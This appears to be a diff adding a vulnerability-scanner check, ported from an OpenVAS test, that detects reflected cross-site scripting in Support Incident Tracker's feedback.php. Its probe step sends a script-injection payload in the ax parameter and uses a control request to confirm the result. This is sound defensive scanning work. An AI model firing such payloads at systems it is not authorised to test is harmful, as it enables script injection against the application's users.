@@ -1,0 +1,101 @@
+# Support Incident Tracker (SiT!) <= 3.62 — reflected cross-site scripting in feedback.php (no CVE)
+#
+# feedback.php?ax=<value> prints the ax parameter into the page without escaping.
+#
+# Detection (QoD 75, category xss): index.php under /sit, /sitracker, /support or the web root must answer HTTP 200
+# with a page naming Support Incident Tracker that does not echo the request; feedback.php?ax=--><script>alert(/<random>/)</script>
+# must then answer HTTP 200 with the script tag returned unescaped. Control: the same request with ax set to the bare
+# marker must reflect it without the markup, so a server that mirrors the request line is not reported.
+#
+# Ported from OpenVAS/Greenbone NVT 2011/gb_support_incident_tracker_46671.nasl (GPL-2.0-only).
+# Improvement: random marker instead of a fixed string, and a control request.
+uid: ea9a8017-9c95-4235-a1e9-8989f9d51130
+name: "Support Incident Tracker feedback.php cross-site scripting"
+description: |
+  The feedback.php page of Support Incident Tracker (SiT!) 3.62 and earlier writes the ax request parameter into its
+  page without escaping it, so a crafted link runs script in the browser of whoever opens it.
+
+  The test checks that a SiT! page is served, requests feedback.php with an ax value that closes an HTML comment and
+  injects a script tag carrying a random marker, and reports the server when the markup is returned unescaped.
+  Nothing is stored on the target.
+cves: []
+severity: medium
+category: xss
+confidence_base: 0.30
+tags: [sit, sitracker, support-incident-tracker, php, xss, reflected]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ m: "noctis" + rand_hex(6) }
+    store_as: g
+
+  - id: init-l
+    action: set_var
+    var_name: l
+    var_value: {connected: false, banner: ""}
+    loop:
+      var: dir
+      over: ["/sit", "/sitracker", "/support", ""]
+
+  - id: init-p
+    action: set_var
+    var_name: p
+    var_value: {connected: false, banner: ""}
+
+  - id: init-c
+    action: set_var
+    var_name: c
+    var_value: {connected: false, banner: ""}
+
+  - id: landing
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/index.php?x={{g.m}} HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: l
+
+  - id: probe
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/feedback.php?ax=--><script>alert(/{{g.m}}/)</script> HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    condition: "l.connected == true && type_of(l.banner) == \"string\" && (l.banner.starts_with(\"HTTP/1.0 200\") || l.banner.starts_with(\"HTTP/1.1 200\")) && l.banner.contains(\"Support Incident Tracker\") && !l.banner.contains(g.m)"
+    timeout_secs: 10
+    store_as: p
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}/feedback.php?ax={{g.m}} HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    condition: "p.connected == true && type_of(p.banner) == \"string\" && p.banner.contains(\"<script>alert(/\" + g.m + \"/)</script>\")"
+    timeout_secs: 10
+    store_as: c
+
+  - id: verdict
+    action: script
+    code: |
+      let inj = "<script>alert(/" + g.m + "/)</script>";
+      let pb = if type_of(p.banner) == "string" { p.banner } else { "" };
+      let cb = if type_of(c.banner) == "string" { c.banner } else { "" };
+      let hit_p = (pb.starts_with("HTTP/1.0 200") || pb.starts_with("HTTP/1.1 200")) && pb.contains(inj);
+      #{ hit: hit_p && c.connected == true && !cb.contains(inj) && cb.contains(g.m) }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.hit
+    pattern: "^true$"
+    condition: "res.hit"
+    on_match:
+      finding:
+        title: "Support Incident Tracker feedback.php cross-site scripting"
+        description: "feedback.php returned the injected script markup from the ax parameter unescaped, while a request with a plain value was reflected as text."
+        remediation: "Update Support Incident Tracker to a release that escapes the ax parameter in feedback.php."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "{{dir}}/feedback.php reflected the injected script carrying the random marker unescaped"
+      stop: true
